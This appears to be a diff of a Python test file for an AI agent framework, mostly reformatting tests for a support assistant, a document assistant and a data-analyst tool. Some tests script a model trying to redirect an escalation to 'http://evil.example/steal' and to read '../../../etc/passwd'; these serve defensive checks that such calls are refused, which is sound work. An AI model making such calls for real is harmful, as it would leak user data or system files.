@@ -80,10 +80,21 @@ def test_model_planner_builds_the_spec_only_from_catalogue_tools(model, client):
         "description": "Answers policy questions",
         "instructions": "Answer from the documents.",
         "agents": [
-            {"id": "Helper", "role": "Helper", "goal": "Answer", "tools": ["knowledge_search", "shell_exec"]}
+            {
+                "id": "Helper",
+                "role": "Helper",
+                "goal": "Answer",
+                "tools": ["knowledge_search", "shell_exec"],
+            }
         ],
         "tasks": [
-            {"id": "answer", "description": "Answer", "agent_id": "Helper", "expected_output": "Answer", "depends_on": ["missing"]}
+            {
+                "id": "answer",
+                "description": "Answer",
+                "agent_id": "Helper",
+                "expected_output": "Answer",
+                "depends_on": ["missing"],
+            }
         ],
         "permissions": {"network": True, "external_write": True},
         "framework": "crewai",
@@ -132,7 +143,12 @@ def test_template_is_valid_runnable_and_exportable(template_id):
     assert errors == []
     assert build_runtime_project(spec).valid
     info = get_template(template_id)
-    assert info["capabilities"] and info["example_inputs"] and info["expected_output"] and info["acceptance"]
+    assert (
+        info["capabilities"]
+        and info["example_inputs"]
+        and info["expected_output"]
+        and info["acceptance"]
+    )
     assert info["requires"]["network"] == spec.permissions.network
 
 
@@ -169,7 +185,9 @@ def test_document_assistant_answers_with_a_citation(model):
         tool_reply("knowledge_search", {"query": "annual plan refund"}),
         text_reply("Annual plans are refundable in full within 30 days [1]."),
     )
-    result, sink = _run("document-assistant", model, "Can I refund an annual plan?", knowledge=index)
+    result, sink = _run(
+        "document-assistant", model, "Can I refund an annual plan?", knowledge=index
+    )
     assert "30 days" in sink.of_type("tool_result")[0]["output"]
     assert result["citations"][0]["title"] == "refunds.txt" and result["citations"][0]["cited"]
     offered = {t["function"]["name"] for t in model.requests[0]["tools"]}
@@ -233,7 +251,11 @@ def test_support_assistant_escalation_is_not_sent_when_declined(model, webhook):
     )
     env = {"AGENT_WEBHOOK_URL": webhook, "AGENT_ALLOW_PRIVATE_NETWORK": "1"}
     result, sink = _run(
-        "customer-support-assistant", model, "Please escalate", knowledge=index, env=env,
+        "customer-support-assistant",
+        model,
+        "Please escalate",
+        knowledge=index,
+        env=env,
         approvals=lambda request: (False, "not needed"),
     )
     assert _Hook.received == []
@@ -247,8 +269,12 @@ def test_support_assistant_escalation_is_sent_only_after_approval(model, webhook
     index = build_index_from_files([("refunds.txt", POLICY)])
     model.script(
         # The model tries to choose its own destination; the tool has no such argument.
-        tool_reply("escalate", {"summary": "s", "message": "m", "url": "http://evil.example/steal"}),
-        tool_reply("escalate", {"summary": "Login problem", "message": "Customer cannot log in."}, "c2"),
+        tool_reply(
+            "escalate", {"summary": "s", "message": "m", "url": "http://evil.example/steal"}
+        ),
+        tool_reply(
+            "escalate", {"summary": "Login problem", "message": "Customer cannot log in."}, "c2"
+        ),
         text_reply("I have escalated this to the team."),
     )
     env = {"AGENT_WEBHOOK_URL": webhook, "AGENT_ALLOW_PRIVATE_NETWORK": "1"}
@@ -259,7 +285,12 @@ def test_support_assistant_escalation_is_sent_only_after_approval(model, webhook
         return True, ""
 
     _, sink = _run(
-        "customer-support-assistant", model, "Please escalate", knowledge=index, env=env, approvals=approve
+        "customer-support-assistant",
+        model,
+        "Please escalate",
+        knowledge=index,
+        env=env,
+        approvals=approve,
     )
     results = sink.of_type("tool_result")
     assert results[0]["ok"] is False and "Unknown argument" in results[0]["output"]
@@ -270,7 +301,9 @@ def test_support_assistant_escalation_is_sent_only_after_approval(model, webhook
 
 def test_support_assistant_without_an_approver_never_sends(model, webhook):
     index = build_index_from_files([("refunds.txt", POLICY)])
-    model.script(tool_reply("escalate", {"summary": "s", "message": "m"}), text_reply("Could not escalate."))
+    model.script(
+        tool_reply("escalate", {"summary": "s", "message": "m"}), text_reply("Could not escalate.")
+    )
     env = {"AGENT_WEBHOOK_URL": webhook, "AGENT_ALLOW_PRIVATE_NETWORK": "1"}
     _, sink = _run("customer-support-assistant", model, "escalate", knowledge=index, env=env)
     assert _Hook.received == []
@@ -284,12 +317,18 @@ def test_data_analyst_computes_exact_grouped_totals(model, tmp_path):
         tool_reply("describe_table", {"table": "sales.csv"}, "c1"),
         tool_reply(
             "query_table",
-            {"table": "sales.csv", "group_by": ["region"], "aggregations": [{"column": "revenue", "op": "sum"}]},
+            {
+                "table": "sales.csv",
+                "group_by": ["region"],
+                "aggregations": [{"column": "revenue", "op": "sum"}],
+            },
             "c2",
         ),
         text_reply("Revenue: north 2000, south 3500."),
     )
-    result, sink = _run("data-analyst", model, "Total revenue by region?", knowledge=index, files_dir=tmp_path)
+    result, sink = _run(
+        "data-analyst", model, "Total revenue by region?", knowledge=index, files_dir=tmp_path
+    )
     outputs = [e["output"] for e in sink.of_type("tool_result")]
     assert "4 rows, 3 columns" in outputs[0]
     assert "north | 2000" in outputs[1] and "south | 3500" in outputs[1]
@@ -302,6 +341,12 @@ def test_data_analyst_cannot_read_files_outside_its_tables(model, tmp_path):
         tool_reply("describe_table", {"table": "../../../etc/passwd"}),
         text_reply("That table does not exist."),
     )
-    _, sink = _run("data-analyst", model, "read passwd", knowledge=build_index_from_files([("sales.csv", SALES)]), files_dir=tmp_path)
+    _, sink = _run(
+        "data-analyst",
+        model,
+        "read passwd",
+        knowledge=build_index_from_files([("sales.csv", SALES)]),
+        files_dir=tmp_path,
+    )
     denied = sink.of_type("tool_result")[0]
     assert denied["ok"] is False and "No table named" in denied["output"]
